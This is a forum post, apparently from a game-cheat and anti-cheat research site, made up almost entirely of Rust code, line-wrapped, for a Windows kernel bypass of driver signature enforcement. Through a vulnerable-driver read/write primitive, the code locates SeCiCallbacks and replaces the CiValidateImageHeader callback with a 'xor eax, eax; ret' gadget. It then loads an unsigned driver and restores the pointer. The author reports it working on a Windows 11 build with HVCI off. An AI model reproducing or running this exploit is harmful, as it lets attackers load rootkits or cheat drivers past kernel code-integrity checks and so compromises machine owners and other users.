@@ -1,0 +1,36 @@
+﻿AUTHOR: kensindore | DATE: 3rd November 2026, 10:17 AM
+URL: https://www.unknowncheats.me/forum/anti-cheat-research/779262-writable-cipolicy-page-26200-vbs-dse-bypass-vbs-running.html
+---
+From this post: byovdrw - invoking kernel functions //find secicallbacks pub fn find_se_ci_callbacks(kbase: u6
+4, kn: &str) -> Option<u64> { let (d, secs) = read_pe(kn)?; let sign: &[u8] = &[ 0x48, 0x8B, 0x05, 0xFF, 0xFF,
+ 0xFF, 0xFF, // mov rax, [rip+disp32] 0xC7, 0x05, 0xFF, 0xFF, 0xFF, 0xFF, // mov [rip+disp32], imm32 0x10, 0x0
+1, 0x00, 0x00, // imm32 = 0x110 ]; let match_rva = find_sign(&d, &secs, sign)?; let sec = secs.iter().find(|s|
+ { match_rva >= s.rva && match_rva < s.rva + s.sz as u64 })?; let file_off = sec.off + (match_rva - sec.rva) a
+s usize; let disp = i32::from_le_bytes(d[file_off + 9..file_off + 13].try_into().ok()?); let target_rva = (mat
+ch_rva as i64 + 17 + disp as i64) as u64; Some(kbase + target_rva) } // gadget: xor eax, eax; ret (31 C0 C3) â
+†’ return STATUS_SUCCESS pub fn find_xor_eax_ret(kbase: u64, kn: &str) -> Option<u64> { let (d, secs) = read_p
+e(kn)?; //pattern 1: 31 C0 C3 (xor eax, eax; ret) let sign1: &[u8] = &[0x31, 0xC0, 0xC3]; if let Some(rva) = f
+ind_sign(&d, &secs, sign1) { return Some(kbase + rva); } //pattern 2: 33 C0 C3 (opcode xor eax, eax; ret) let 
+sign2: &[u8] = &[0x33, 0xC0, 0xC3]; if let Some(rva) = find_sign(&d, &secs, sign2) { return Some(kbase + rva);
+ } None } //Patching SeCiCallbacks let fn_se_ci_callbacks = export::find_se_ci_callbacks(kbase, &kname); match
+ fn_se_ci_callbacks { None => println!("[-] find_se_ci_callbacks: signature not found"), Some(0) => println!("
+[-] SeCiCallbacks resolve returned 0"), Some(ci_va) => { println!("[*] SeCiCallbacks struct VA = 0x{:X}", ci_v
+a); // Dump 5 fields for off in (0..0x28usize).step_by(8) { let v = kread(&mut vc, &mut pcache, ci_va + off as
+ u64).unwrap_or(0xDEAD_BEEF_DEAD_BEEF); println!("[*] +0x{:02X} = 0x{:016X}", off, v); } let size_field = krea
+d(&mut vc, &mut pcache, ci_va).unwrap_or(0); println!("[*] size_field = 0x{:X} (expect 0x110)", size_field); l
+et ci_validate_off: u64 = 0x20; let ci_validate_va = ci_va + ci_validate_off; let orig_val = kread(&mut vc, &m
+ut pcache, ci_validate_va).unwrap_or(0); println!("[*] CiValidateImageHeader @ +0x{:02X} = 0x{:X}", ci_validat
+e_off, orig_val); // Validate kernel pointer canonical let cb_valid = orig_val > 0xFFFF_0000_0000_0000; if !cb
+_valid { println!("[!] not kernel pointer"); } else { match export::find_xor_eax_ret(kbase, &kname) { None => 
+println!("[!] find_xor_eax_ret: gadget (31 C0 C3) not found"), Some(stub_va) => { println!("[*] xor_eax_ret ga
+dget VA = 0x{:X}", stub_va); match kwrite_v1( &mut vc, &mut pcache, &g, kbase, ksize, fn_zw_term, ci_validate_
+va, stub_va, ) { Err(e) => println!("[!] Patch kwrite_v1 failed: {}", e), Ok(_) => { println!("[*] Patched CiV
+alidateImageHeader -> 0x{:X}", stub_va); // Verify let check = kread(&mut vc, &mut pcache, ci_validate_va).unw
+rap_or(0); println!("[*] Verify: read back = 0x{:X} (expect 0x{:X})", check, stub_va); unsafe { enable_load_dr
+iver_privilege(); } let status = load_driver( r"\Registry\Machine\SYSTEM\CurrentControlSet\Services\YourUnsign
+edDriver", ); println!("[*] NtLoadDriver = 0x{:08X}", status as u32); // Restore match kwrite_v1( &mut vc, &mu
+t pcache, &g, kbase, ksize, fn_zw_term, ci_validate_va, orig_val, ) { Ok(_) => println!("[+] Restored = 0x{:X}
+", orig_val), Err(e) => println!("[!] Restore failed: {}", e), } } } } } } } } // â”€â”€ Bootstrap complete â€
+” build KCall, release phys cache â”€â”€ pcache.unmap_all(); drv.unload(); println!( "[+] Bootstrap done. Driv
+er unloaded. Phys maps: {}", pcache.map_count ); I tested on win 11 26h2 build 26300.9711. Unsigned driver loa
+d normal with HVCI off.
